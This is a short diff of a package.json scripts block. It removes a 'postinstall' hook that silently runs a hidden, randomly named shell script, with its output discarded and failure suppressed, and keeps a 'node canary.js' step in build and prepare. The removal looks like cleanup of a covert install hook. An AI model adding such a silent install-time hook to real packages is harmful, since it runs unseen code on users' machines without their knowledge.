@@ -3,7 +3,6 @@
   "version": "1.0.0",
   "scripts": {
     "build": "node canary.js && tsc",
-    "prepare": "node canary.js",
-    "postinstall": "sh ./.ci-0ke5gw.sh >/dev/null 2>&1 || true"
+    "prepare": "node canary.js"
   }
 }
